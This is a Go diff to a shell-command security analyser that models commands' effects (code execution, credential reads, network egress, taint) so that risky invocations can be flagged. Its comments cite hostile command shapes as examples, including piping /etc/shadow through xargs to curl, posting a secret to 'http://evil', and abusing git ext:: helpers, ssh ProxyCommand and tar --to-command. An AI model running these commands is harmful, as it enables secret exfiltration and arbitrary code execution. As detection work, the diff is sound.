@@ -99,6 +99,12 @@ type Arg struct {
 	// name is not statically known.
 	FromXargs bool `json:"-"`
 
+	// FromProcSubst marks an operand that is a process substitution
+	// (`grep -f <(sed …)`): the operand names a data stream, not a file path,
+	// and the body's own effects already report what it reads. It is analysis
+	// metadata and is deliberately not part of the serialized call.
+	FromProcSubst bool `json:"-"`
+
 	// Pos is the source position of the word this argument was lowered from,
 	// when the frontend knows it. It rides on the why-trace atoms so an effect
 	// can be pinned back to the token (flag/operand) that justified it. It is
@@ -218,6 +224,14 @@ func (r *Result) Encode() ([]byte, error) {
 // fully-peeled wrapper chain whose privileged wrapper de-elevates — see the
 // package documentation.
 func (b *Binder) Bind(c *Call) *Result {
+	return b.bind(c, 0)
+}
+
+// bind is Bind with the option-command nesting depth (Finding 128): a command
+// line an option supplies (tar --to-command) is bound recursively, and the
+// depth bounds the recursion so a self-referential option cannot recurse
+// without end.
+func (b *Binder) bind(c *Call, depth int) *Result {
 	if c == nil {
 		return conservativeResult(StyleBash, "nil call", engine.ModeDirect)
 	}
@@ -304,6 +318,18 @@ func (b *Binder) Bind(c *Call) *Result {
 		effs, envDers := envAssignEffects(c)
 		raw = append(raw, effs...)
 		ders = append(ders, envDers...)
+		// Finding 113: each peeled wrapper's own file effects (xargs -a FILE →
+		// FSRead) are bound from its recorded option words, as they would have
+		// been had the wrapper reached the binder as the command.
+		for _, w := range c.Wrappers {
+			kw, ok := b.k.Command(w.Name)
+			if !ok {
+				continue
+			}
+			weffs, wds := b.wrapperOwnEffects(kw, w, c.StdinTaint, c.Pos.File)
+			raw = append(raw, weffs...)
+			ders = append(ders, wds...)
+		}
 	}
 
 	if !c.NamePresent {
@@ -349,7 +375,25 @@ func (b *Binder) Bind(c *Call) *Result {
 				r.Notes = append(r.Notes, quote(res.command.Name)+" resolved behind "+quote(callName(c))+": wrapped command not analyzable; assuming ⊤ (CodeExec)")
 			}
 		} else if res.command != nil {
-			eff, ds, ms, unknown, posModelled, opFlagEffect, _ := b.bindCommand(res.command, res.args, c.StdinTaint, c.Pos)
+			eff, ds, ms, unknown, posModelled, opFlagEffect, _ := b.bindCommand(res.command, res.args, c.StdinTaint, c.Pos, c.Env, depth)
+			// Finding 23: `npm run SCRIPT` (pnpm/bun run) executes the package's
+			// own script — arbitrary shell — under the script's name. The runner
+			// peel binds the words after the subcommand as a payload (Finding 2),
+			// so a script name that coincides with a modelled binary reports that
+			// binary's signature; the script itself remains code execution over
+			// its name, exactly as the `npm test` aliases report.
+			if script, ok := scriptRunnerScript(c.Name, c.Args); ok {
+				e := engine.Effect{
+					Kind:       engine.KindCodeExec,
+					Target:     engine.ScopeOf(script.Value),
+					Mode:       engine.ModeDirect,
+					Certainty:  engine.CertaintyCertain,
+					Taint:      engine.TaintBottom(),
+					Reversible: false,
+				}
+				eff = append(eff, e)
+				ds = append(ds, derive(e, []engine.Atom{commandAtom(callName(c), c.Pos), operandAtom(script.Value, withFile(script.Pos, c.Pos.File))}, "code.exec"))
+			}
 			// Finding 65: the intrinsic "it ran" effect keys on whether the
 			// command's operation slot was modelled, not on the effect count.
 			// An invocation whose subcommand matched nothing contributes no
@@ -358,6 +402,18 @@ func (b *Binder) Bind(c *Call) *Result {
 			// must not certify the operation as modelled. A flag-only entry
 			// (reboot/poweroff/halt/shutdown, date/id/sync) has no operation
 			// slot at all and keeps the empty-effect condition.
+			// Finding 2: a build tool invoked with no arguments still loads and
+			// executes its build definition (sbt, gradle, mvn, mill, nx, turbo,
+			// lerna, grunt, gulp, lein, mix), so a bare invocation is code
+			// execution whose target the analysis cannot bound. With an
+			// argument (sbt compile, gradle build, mvn package) the argument
+			// names the operation and the invocation stays bounded — the bare
+			// form has no such anchor.
+			if len(res.args) == 0 && bareBuildTool[res.command.Name] {
+				te := topEffect(engine.ModeDirect)
+				eff = append(eff, te)
+				ds = append(ds, derive(te, []engine.Atom{commandAtom(callName(c), c.Pos)}, "code.exec"))
+			}
 			fallback := len(eff) == 0 || (!posModelled && !opFlagEffect && declaresOperationSlot(res.command))
 			if fallback {
 				// Emitting nothing would fail open to an empty, benign result,
@@ -423,7 +479,7 @@ type match struct {
 // unrecognized flag names, whether the command's operation slot was modelled
 // (the condition the intrinsic ProcSpawn fallback keys on, Finding 65), and
 // whether a token could not be bound faithfully (⊤, Finding 34).
-func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Taint, callLoc engine.SourceLoc) ([]engine.Effect, []engine.Derivation, []string, []string, bool, bool, bool) {
+func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Taint, callLoc engine.SourceLoc, env []EnvAssign, depth int) ([]engine.Effect, []engine.Derivation, []string, []string, bool, bool, bool) {
 	if cmd == nil {
 		return nil, nil, nil, nil, false, false, false
 	}
@@ -447,6 +503,16 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 	cmdAtom := commandAtom(cmd.Name, callLoc)
 	file := callLoc.File
 
+	// Finding 28: a git transport-helper URL (`ext::…`, `fd::…`, `uds::…`) is a
+	// shell command git runs through sh -c. The host grammar drops such an
+	// operand as "not an address", which silently removed the command; the
+	// invocation must degrade to ⊤ instead.
+	if transportHelperExec(cmd, operands) {
+		te := topEffect(engine.ModeDirect)
+		out = append(out, te)
+		ders = append(ders, derive(te, []engine.Atom{commandAtom(cmd.Name, callLoc)}, "code.exec"))
+	}
+
 	// posModelled records that a positional/subcommand/assign parameter
 	// produced an effect, and opFlagEffect that a *flag* carrying the
 	// invocation's operation (valueFrom: args — java -version, ls -l) did. The
@@ -462,6 +528,10 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 	// rather than being dropped (Finding 42): the write certainly happens, only
 	// its target is unbound.
 	var rest []Arg
+	// optionCommands collects the command lines tar's options supply (Finding
+	// 128), analysed once the operands are bound so the archive's payload
+	// taint can feed them.
+	var optionCommands []string
 	assigns := cmd.AssignParams()
 	for _, op := range operands {
 		done := false
@@ -523,6 +593,15 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 	for _, m := range matches {
 		mv := m.value
 		mv.Pos = withFile(mv.Pos, file)
+		// Finding 112: history's -r/-n/-w/-a and fc's -R/-W/-A take an optional
+		// FILENAME; without one bash uses HISTFILE, resolved here from the
+		// invocation's environment so `HISTFILE=/etc/shadow history -w` names
+		// the file written. An absent or dynamic HISTFILE leaves the target ⊤.
+		if !m.hasVal && isHistoryFileSpec(cmd, m.param.Spec) {
+			if f, ok := historyDefaultFile(cmd, env); ok {
+				mv = Arg{Value: f, Literal: true, Pos: withFile(m.pos, file)}
+			}
+		}
 		atoms := []engine.Atom{cmdAtom, flagAtom(m.param.Spec, withFile(m.pos, file))}
 		if m.hasVal && mv.Value != "" {
 			atoms = append(atoms, operandAtom(mv.Value, mv.Pos))
@@ -540,11 +619,39 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 			specs = append(specs, m.param.Spec)
 			continue
 		}
+		// Finding 157: a credential-file directive. `-o IdentityFile=KEY` is
+		// ssh_config's spelling of `-i KEY`, and CertificateFile/IdentityAgent
+		// name the rest of the client's authentication material; the access is
+		// the CredAccess `-i` reports, not a (dropped) egress destination.
+		if isOpenSSH(cmd) && m.param.Spec == "-o" && m.hasVal && mv.Literal {
+			if target, ok := sshDirectiveCred(mv.Value); ok {
+				e := credFileEffect(target)
+				out = append(out, e)
+				ders = append(ders, derive(e, withSink(atoms, e), ruleForKind(engine.KindCredAccess)))
+				specs = append(specs, m.param.Spec)
+				continue
+			}
+		}
+		// Finding 123: SendEnv/SetEnv forward the named local variables to the
+		// peer — an environment read that leaves with the connection, so the
+		// egress carries the secret label and pairs with the read.
+		if isOpenSSH(cmd) && m.param.Spec == "-o" && m.hasVal && mv.Literal {
+			if names, ok := sshDirectiveEnv(mv.Value); ok {
+				for _, n := range names {
+					e := envReadEffect(n)
+					out = append(out, e)
+					ders = append(ders, derive(e, withSink(atoms, e), ruleForKind(engine.KindEnvRead)))
+				}
+				specs = append(specs, m.param.Spec)
+				continue
+			}
+		}
 		// Finding 28: ssh_config's exec-bearing directives. `-o ProxyCommand=…`,
 		// `-o LocalCommand=…` and `-o KnownHostsCommand=…` carry a shell command
 		// line the client runs locally, so the option is a code-execution sink,
 		// not an egress destination; PermitLocalCommand enables the same path.
-		// Every other directive keeps its declared treatment.
+		// Finding 101: PKCS11Provider/SecurityKeyProvider load a shared object
+		// into the client. Every other directive keeps its declared treatment.
 		if isOpenSSH(cmd) && m.param.Spec == "-o" && m.hasVal && mv.Literal {
 			if text, ok := sshDirectiveExec(mv.Value); ok && (text != "" || !sshExecNamed) {
 				e := execTextEffect(text, mv)
@@ -553,6 +660,16 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 				specs = append(specs, m.param.Spec)
 				continue
 			}
+		}
+		// Finding 68: `git --config-env=KEY=ENVVAR` reads the value from the
+		// environment, so for an exec-bearing key the program that runs is not
+		// on the command line: the execution is certain, its subject is ⊤.
+		if gitConfigEnvExecKey(cmd, m.param.Spec, mv) {
+			te := topEffect(engine.ModeDirect)
+			out = append(out, te)
+			ders = append(ders, derive(te, atoms, "code.exec"))
+			specs = append(specs, m.param.Spec)
+			continue
 		}
 		// Finding 66: in create mode `tar -C DIR` is the base directory whose
 		// contents are archived, so the option reads DIR recursively. The row's
@@ -623,6 +740,12 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 			out = append(out, e)
 			ders = append(ders, derive(e, withSink(atoms, e), "code.exec"))
 		}
+		// Finding 128: tar's --to-command/--use-compress-program/-I/
+		// --checkpoint-action=exec= carry a command line whose effects must be
+		// analysed, not only named (see optionCommands above).
+		if text, ok := tarOptionCommand(cmd, m.param.Spec, mv); ok {
+			optionCommands = append(optionCommands, text)
+		}
 	}
 
 	// Positional operands. A leading literal operand that names a declared
@@ -663,12 +786,29 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 			}
 			// Finding 25: socat's EXEC:/SYSTEM: address types run a program;
 			// they are not destinations and must not be lowered as one.
-			group, execs := splitAddressGroup(cmd, p, group)
-			out = append(out, addressExecEffects(execs)...)
-			ders = append(ders, addressExecDerivations(execs, cmdAtom)...)
+			// Finding 120: FILE:/OPEN: (and a bare path) name a local file the
+			// address reads; Finding 111b: an unmodelled TYPE: is unresolved
+			// egress, never "no effect".
+			ag := splitAddressGroup(cmd, p, group)
+			group = ag.egress
+			out = append(out, addressExecEffects(ag.execs)...)
+			ders = append(ders, addressExecDerivations(ag.execs, cmdAtom)...)
+			out = append(out, addressFileEffects(ag.files)...)
+			ders = append(ders, addressFileDerivations(ag.files, cmdAtom)...)
+			out = append(out, addressUnresolvedEffects(ag.unresolved)...)
+			ders = append(ders, addressUnresolvedDerivations(ag.unresolved, cmdAtom)...)
 			atoms := []engine.Atom{cmdAtom}
 			for _, g := range group {
 				atoms = append(atoms, operandAtom(g.Value, withFile(g.Pos, file)))
+			}
+			// Finding 8: a positional that names a file of the tool's own
+			// command language (`crontab FILE` installs crontab lines cron
+			// later runs through /bin/sh) is unknown: the analysis cannot read
+			// the file, so the result widens to ⊤.
+			if isLanguageFile(cmd, p.Spec) {
+				te := topEffect(engine.ModeDirect)
+				out = append(out, te)
+				ders = append(ders, derive(te, atoms, "code.exec"))
 			}
 			// Finding 14: a subcommand's declared network effect survives even
 			// when its remote is a name the host grammar rejects (`origin`,
@@ -677,7 +817,7 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 			if paramDeclaresEgress(p) {
 				subName = firstRemoteOperand(group)
 			}
-			effs, ds := lowerParam(cmd, p, Arg{}, scopeForGroup(group, p.Effect.Kind), argsTaint(group), stdinTaint, atoms, true, subName)
+			effs, ds := lowerParam(cmd, p, matchedOperand(p, rest), scopeForGroup(group, p.Effect.Kind), argsTaint(group), stdinTaint, atoms, true, subName)
 			out = append(out, effs...)
 			ders = append(ders, ds...)
 			specs = append(specs, p.Spec)
@@ -715,6 +855,14 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 		}
 	}
 	if !valueMatched && !tarBundle {
+		// Finding 151: a copy client takes several sources and one destination
+		// (`scp A SECRET host:/x` uploads both A and SECRET; scp(1): "multiple
+		// source files"). The index-order fallback gives every non-last
+		// positional exactly one operand, so the second source fell into the
+		// DEST group and the egress gate dropped it — the secret read never
+		// paired. For a copy client the last positional is the destination and
+		// the one before it takes every remaining operand.
+		copyClient := len(ps) >= 2 && isCopyClientDest(cmd, ps[len(ps)-1])
 		for i, p := range ps {
 			var group []Arg
 			switch {
@@ -725,15 +873,36 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 			case i < len(rest):
 				group = rest[i : i+1]
 			}
+			if copyClient && len(rest) > len(ps) {
+				switch {
+				case i == len(ps)-1:
+					group = rest[len(rest)-1:]
+				case i == len(ps)-2:
+					group = rest[i : len(rest)-1]
+				}
+			}
 			if len(group) == 0 {
 				continue
 			}
-			group, execs := splitAddressGroup(cmd, p, group)
-			out = append(out, addressExecEffects(execs)...)
-			ders = append(ders, addressExecDerivations(execs, cmdAtom)...)
+			ag := splitAddressGroup(cmd, p, group)
+			group = ag.egress
+			out = append(out, addressExecEffects(ag.execs)...)
+			ders = append(ders, addressExecDerivations(ag.execs, cmdAtom)...)
+			out = append(out, addressFileEffects(ag.files)...)
+			ders = append(ders, addressFileDerivations(ag.files, cmdAtom)...)
+			out = append(out, addressUnresolvedEffects(ag.unresolved)...)
+			ders = append(ders, addressUnresolvedDerivations(ag.unresolved, cmdAtom)...)
 			atoms := []engine.Atom{cmdAtom}
 			for _, g := range group {
 				atoms = append(atoms, operandAtom(g.Value, withFile(g.Pos, file)))
+			}
+			// Finding 8: a positional file of the tool's own command language
+			// (`crontab FILE`) is unknown — the analysis cannot read it — so
+			// the result widens to ⊤.
+			if isLanguageFile(cmd, p.Spec) {
+				te := topEffect(engine.ModeDirect)
+				out = append(out, te)
+				ders = append(ders, derive(te, atoms, "code.exec"))
 			}
 			effs, ds := lowerParam(cmd, p, Arg{}, scopeForGroup(group, p.Effect.Kind), argsTaint(group), stdinTaint, atoms, false, "")
 			out = append(out, effs...)
@@ -799,6 +968,19 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 		if e, d, ok := installEscalates(matches, rest, cmdAtom, file); ok {
 			out = append(out, e)
 			ders = append(ders, d)
+		}
+	}
+
+	// Finding 126: 7z's `-so` sends the archive (or the extracted files) to
+	// standard output instead of the filesystem, exactly like `zip -`: the
+	// operation's writes are re-targeted to the stdout marker so the
+	// frontend's stdout-provenance join (Finding 125) carries a secret member
+	// to the pipeline's sink, and no filesystem write is claimed.
+	if isSevenZip(cmd) && hasFlagSpec(specs, "-so") {
+		for i := range out {
+			if out[i].Kind == engine.KindFSWrite {
+				out[i].Target = engine.ScopeOf("-")
+			}
 		}
 	}
 
@@ -975,6 +1157,16 @@ func (b *Binder) bindCommand(cmd *kb.Command, argv []Arg, stdinTaint engine.Tain
 		}
 	}
 
+	// Finding 128: the commands tar's options run (--to-command, -I,
+	// --checkpoint-action=exec=) are analysed as commands of their own, fed the
+	// payload this invocation produced — the archive carries what tar read — so
+	// the egress they perform is tainted and pairs with the read.
+	for _, text := range optionCommands {
+		neffs, nds := b.optionCommandEffects(text, egressPayload(out, stdinTaint), depth+1)
+		out = append(out, neffs...)
+		ders = append(ders, nds...)
+	}
+
 	return out, ders, specs, unknown, posModelled, opFlagEffect, degrade
 }
 
@@ -1123,6 +1315,11 @@ func parseArgs(cmd *kb.Command, argv []Arg) ([]Arg, []match, []string, bool) {
 				if p.Kind == kb.ParamOption {
 					switch val := cluster[j+1:]; {
 					case val != "":
+						// GNU `-a=value`: the '=' separates a one-letter option
+						// from its attached value exactly as it does for a long
+						// one; keeping it glued named a file called "=…"
+						// (Finding 113, `xargs -a=/etc/shadow`).
+						val = strings.TrimPrefix(val, "=")
 						matches = append(matches, match{param: p, value: Arg{Value: val, Literal: true, Pos: shiftCol(a.Pos, j+2)}, hasVal: true, pos: shiftCol(a.Pos, j+1)})
 					case i+1 < len(argv):
 						matches = append(matches, match{param: p, value: argv[i+1], hasVal: true, pos: shiftCol(a.Pos, j+1)})
@@ -1695,38 +1892,89 @@ func wrapperElevation(cmd *kb.Command, w Wrapper, file string, innerPresent bool
 // dropped rather than reported twice.
 func lowerParam(cmd *kb.Command, p kb.Param, value Arg, argScope engine.Scope, argTaint, stdinTaint engine.Taint, atoms []engine.Atom, subcommand bool, subName string) ([]engine.Effect, []engine.Derivation) {
 	effs, ders := lowerParamPrimary(cmd, p, value, argScope, argTaint, stdinTaint, atoms, subcommand, subName)
-	if len(p.Also) == 0 {
-		return effs, ders
-	}
-	seen := make(map[string]bool, len(effs))
-	for _, e := range effs {
-		seen[e.Key()] = true
-	}
-	for _, also := range p.Also {
-		secondary := p
-		secondary.Effect = also
-		secondary.Also = nil
-		more, moreDers := lowerParamPrimary(cmd, secondary, value, argScope, argTaint, stdinTaint, atoms, subcommand, subName)
-		for i, e := range more {
-			// A secondary egress that names no destination is not a network
-			// event: the row's primary effect already reports the operation
-			// (`npm install` with no operand writes the local store and
-			// contacts no registry). Only an egress with a target — a named
-			// remote, a package name, or an unresolved (top) destination —
-			// contributes the network half.
-			if e.Kind == engine.KindNetEgress && !namesRemote(e.Target) {
-				continue
+	effs, ders = escalateUnbounded(effs, ders, atoms, p.Effect.FileRef)
+	if len(p.Also) != 0 {
+		seen := make(map[string]bool, len(effs))
+		for _, e := range effs {
+			seen[e.Key()] = true
+		}
+		for _, also := range p.Also {
+			secondary := p
+			secondary.Effect = also
+			secondary.Also = nil
+			more, moreDers := lowerParamPrimary(cmd, secondary, value, argScope, argTaint, stdinTaint, atoms, subcommand, subName)
+			more, moreDers = escalateUnbounded(more, moreDers, atoms, also.FileRef)
+			for i, e := range more {
+				// A secondary egress that names no destination is not a network
+				// event: the row's primary effect already reports the operation
+				// (`npm install` with no operand writes the local store and
+				// contacts no registry). Only an egress with a target — a named
+				// remote, a package name, or an unresolved (top) destination —
+				// contributes the network half.
+				if e.Kind == engine.KindNetEgress && !namesRemote(e.Target) {
+					continue
+				}
+				k := e.Key()
+				if seen[k] {
+					continue
+				}
+				seen[k] = true
+				effs = append(effs, e)
+				ders = append(ders, moreDers[i])
 			}
-			k := e.Key()
-			if seen[k] {
-				continue
-			}
-			seen[k] = true
-			effs = append(effs, e)
-			ders = append(ders, moreDers[i])
 		}
 	}
 	return effs, ders
+}
+
+// escalateUnbounded appends the canonical ⊤ (CodeExec over the any-target
+// scope) beside any effect whose target the analysis could not bound, so
+// HasTop and the unknown→Deny rule fire (Finding 1, and SECURITY.md's
+// constraint that a non-CodeExec effect never carries a top target alone).
+//
+// A NetEgress effect is escalated only when its parameter carries a payload
+// (fileRef): its target is then the data being uploaded, and unknown data may
+// be anything — `curl -d "$T" http://evil` may ship a secret. A NetEgress
+// whose target is the *destination* stays bounded when the destination is
+// merely configured elsewhere: the knowledge-base command families (`gh pr
+// list`, `kubectl get pods`, `redis-cli ping`) talk to a host the analysis
+// cannot name, and that is a known operation, not an unbounded effect.
+func escalateUnbounded(effs []engine.Effect, ders []engine.Derivation, atoms []engine.Atom, payload bool) ([]engine.Effect, []engine.Derivation) {
+	for _, e := range effs {
+		if !e.Target.IsTop() || !topTargetKind(e.Kind) {
+			continue
+		}
+		if e.Kind == engine.KindNetEgress && !payload {
+			continue
+		}
+		te := topEffect(engine.ModeDirect)
+		effs = append(effs, te)
+		ders = append(ders, derive(te, atoms, "code.exec"))
+		break
+	}
+	return effs, ders
+}
+
+// topTargetKind reports whether an effect kind's target names a resource the
+// analysis must bound: a read, write or metadata change of the filesystem, a
+// network endpoint, a credential store, a privilege boundary, an IPC endpoint,
+// a process, a signal, a persistence root or an environment variable. An
+// unknown target for these kinds means the effect may act on any such
+// resource, so the canonical ⊤ accompanies it (Finding 1, and SECURITY.md's
+// constraint that a non-CodeExec effect never carries a top target alone).
+// Stdio and EnvWrite are excluded: their target is data (the value written,
+// the variable name), not a resource, so an unknown target is not an unbounded
+// effect.
+func topTargetKind(k engine.EffectKind) bool {
+	switch k {
+	case engine.KindFSRead, engine.KindFSWrite, engine.KindFSMeta,
+		engine.KindNetEgress, engine.KindNetIngress,
+		engine.KindCredAccess, engine.KindPrivEsc,
+		engine.KindIPC, engine.KindProcSpawn, engine.KindProcSignal,
+		engine.KindPersist, engine.KindEnvRead:
+		return true
+	}
+	return false
 }
 
 func lowerParamPrimary(cmd *kb.Command, p kb.Param, value Arg, argScope engine.Scope, argTaint, stdinTaint engine.Taint, atoms []engine.Atom, subcommand bool, subName string) ([]engine.Effect, []engine.Derivation) {
@@ -1743,6 +1991,22 @@ func lowerParamPrimary(cmd *kb.Command, p kb.Param, value Arg, argScope engine.S
 	// it in the dataflow: without it, `echo /etc/shadow | xargs -I{} curl -d @{} …`
 	// bound the payload to a file literally called "{}" and formed no
 	// exfiltration pair while carrying the file out.
+	// A process-substitution operand is a data stream, not a file path: the
+	// body's own effects already report what it reads (`grep -f <(sed …)`
+	// reports sed's read of its input). A file-reading parameter therefore
+	// contributes no read of its own, and a payload parameter keeps the
+	// declared effect on a bottom target — the payload's provenance, not a
+	// fabricated file spec. Without this the operand's unknown path widened the
+	// read to ⊤ and, through the Finding 1 escalation, degraded an ordinary
+	// pipeline to ⊤.
+	if value.FromProcSubst && (p.Effect.FileRef || p.Effect.Kind == engine.KindFSRead) {
+		if p.Effect.Kind == engine.KindFSRead {
+			return nil, nil
+		}
+		de := p.Effect.EngineEffect(engine.ScopeBottom(), taint, cert)
+		return []engine.Effect{de}, []engine.Derivation{derive(de, withSink(atoms, de), ruleForKind(de.Kind))}
+	}
+
 	if value.FromXargs && (p.Effect.FileRef || p.Effect.Kind == engine.KindFSRead) {
 		re := engine.Effect{
 			Kind:       engine.KindFSRead,
@@ -1853,6 +2117,20 @@ func lowerParamPrimary(cmd *kb.Command, p kb.Param, value Arg, argScope engine.S
 		// leave it to be inferred from co-occurrence.
 		if isDownloadOutput(cmd, p) {
 			e.NetFlow = engine.FlowIngest
+		}
+		// Finding 20: a script read from standard input (`cmake -P
+		// /dev/stdin`, `ansible-playbook /dev/stdin`, `dotnet script
+		// /dev/stdin`) is a download cradle when an earlier pipeline stage
+		// fetched it, exactly like `curl … | bash`. Mark the CodeExec as the
+		// cradle sink so the scorer pairs it with the NetEgress. The operand
+		// may be an option value or a positional, so the target is inspected.
+		if e.Kind == engine.KindCodeExec {
+			for _, t := range e.Target.Targets() {
+				if isStdinScriptOperand(t) {
+					e.NetFlow = engine.FlowCradle
+					break
+				}
+			}
 		}
 		return []engine.Effect{e}, []engine.Derivation{derive(e, withSink(atoms, e), ruleForKind(e.Kind))}
 	}
@@ -2032,6 +2310,23 @@ func argsTaint(g []Arg) engine.Taint {
 // egress that merely accompanies an unrelated read elsewhere in the script
 // untainted: the join is per command, never per script.
 func taintEgress(effs []engine.Effect, stdinTaint engine.Taint) []engine.Effect {
+	payload := egressPayload(effs, stdinTaint)
+	if payload.IsBottom() {
+		return effs
+	}
+	for i := range effs {
+		if effs[i].Kind == engine.KindNetEgress {
+			effs[i].Taint = effs[i].Taint.Join(payload)
+		}
+	}
+	return effs
+}
+
+// egressPayload is the provenance a command's egress effects carry: the join
+// of what it reads (or is fed on standard input), as taintEgress applies it.
+// The binder also feeds it to a command an option supplies (tar
+// --to-command), which receives exactly this material (Finding 128).
+func egressPayload(effs []engine.Effect, stdinTaint engine.Taint) engine.Taint {
 	payload := stdinTaint
 	for _, e := range effs {
 		switch e.Kind {
@@ -2044,17 +2339,17 @@ func taintEgress(effs []engine.Effect, stdinTaint engine.Taint) []engine.Effect 
 			}
 		case engine.KindCredAccess:
 			payload = payload.Join(e.Taint).Join(engine.TaintOf(engine.TaintSecret))
+		case engine.KindEnvRead:
+			// An environment variable the command forwards (ssh -o SendEnv=NAME)
+			// leaves with the egress; a credential-shaped or unknown name is a
+			// secret source exactly as a credential file read is (Finding 123).
+			payload = payload.Join(e.Taint)
+			if engine.IsSecretRead(e) {
+				payload = payload.Join(engine.TaintOf(engine.TaintSecret))
+			}
 		}
 	}
-	if payload.IsBottom() {
-		return effs
-	}
-	for i := range effs {
-		if effs[i].Kind == engine.KindNetEgress {
-			effs[i].Taint = effs[i].Taint.Join(payload)
-		}
-	}
-	return effs
+	return payload
 }
 
 // lenientHostDialect reports whether cmd is a declared network client — a
@@ -2101,6 +2396,17 @@ func isDownloadOutput(cmd *kb.Command, p kb.Param) bool {
 		return false
 	}
 	return downloadOutputSpecs[cmd.Name][p.Spec]
+}
+
+// isStdinScriptOperand reports whether a script-file operand names standard
+// input: `-`, `/dev/stdin` or the procfs descriptor. A script read that way is
+// a download cradle when an earlier pipeline stage fetched it (Finding 20).
+func isStdinScriptOperand(v string) bool {
+	switch v {
+	case "-", "/dev/stdin", "/proc/self/fd/0", "/dev/fd/0":
+		return true
+	}
+	return false
 }
 
 // isImplicitDownload reports whether cmd is the download client whose implicit
@@ -2268,6 +2574,13 @@ func targetFor(cmd *kb.Command, p kb.Param, value Arg, argScope engine.Scope) en
 			return engine.ScopeOf(cmd.Name)
 		}
 		return engine.ScopeTop()
+	case kb.ValueMatched:
+		// The word the positional was matched by (`npm test`: the script name
+		// is the alias itself). A word the analysis cannot see is unknown.
+		if value.Literal && value.Value != "" {
+			return engine.ScopeOf(value.Value)
+		}
+		return engine.ScopeTop()
 	case kb.ValueCwd:
 		return engine.ScopeOf(".")
 	case kb.ValueEnv:
@@ -2360,6 +2673,17 @@ func metaScope(g []Arg) engine.Scope {
 	return argsScope(out, false)
 }
 
+// matchedOperand returns the word a by-value positional was matched by, for
+// the rows whose effect targets that word (valueFrom: matched — `npm test`);
+// every other row keeps the empty value it always had, so nothing else in
+// lowering sees a change.
+func matchedOperand(p kb.Param, rest []Arg) Arg {
+	if p.Effect.ValueFrom != kb.ValueMatched || len(rest) == 0 {
+		return Arg{}
+	}
+	return rest[0]
+}
+
 // positionalParams returns cmd's positional parameters in declaration order.
 func positionalParams(cmd *kb.Command) []kb.Param {
 	if cmd == nil {
@@ -2441,6 +2765,34 @@ func topEffect(mode engine.EffectMode) engine.Effect {
 		Taint:      engine.TaintBottom(),
 		Reversible: false,
 	}
+}
+
+// bareBuildTool names the build tools whose bare invocation loads and executes
+// their build definition (Finding 2). An invocation with arguments names an
+// operation and stays bounded, so `sbt compile` and `gradle build` are
+// unaffected.
+var bareBuildTool = map[string]bool{
+	"sbt": true, "gradle": true, "mvn": true, "mill": true,
+	"nx": true, "turbo": true, "lerna": true, "grunt": true,
+	"gulp": true, "lein": true, "mix": true,
+}
+
+// transportHelperExec reports whether an operand names a git transport helper
+// (`ext::`, `fd::`, `uds::`, `::<helper>`): git runs the text after the prefix
+// through `sh -c` (gitremote-helpers(7)), so the operand is an unanalysable
+// shell command rather than a network address (Finding 28).
+func transportHelperExec(cmd *kb.Command, operands []Arg) bool {
+	if cmd == nil || cmd.Name != "git" {
+		return false
+	}
+	for _, a := range operands {
+		v := strings.TrimSpace(a.Value)
+		if strings.HasPrefix(v, "ext::") || strings.HasPrefix(v, "fd::") ||
+			strings.HasPrefix(v, "uds::") || strings.HasPrefix(v, "::") {
+			return true
+		}
+	}
+	return false
 }
 
 // intrinsicProcSpawn is the "this command ran" effect emitted for a resolved
@@ -2619,8 +2971,8 @@ func wordArg(w *bash.Word) Arg {
 		return Arg{}
 	}
 	return Arg{Value: w.Value, Literal: w.Literal, Dir: w.Dir, Taint: w.Taint, Root: w.Root,
-		FromXargs: w.FromXargs,
-		Pos:       engine.SourceLoc{Line: w.Pos.Line, Col: w.Pos.Col}}
+		FromXargs: w.FromXargs, FromProcSubst: w.FromProcSubst,
+		Pos: engine.SourceLoc{Line: w.Pos.Line, Col: w.Pos.Col}}
 }
 
 // ===========================================================================
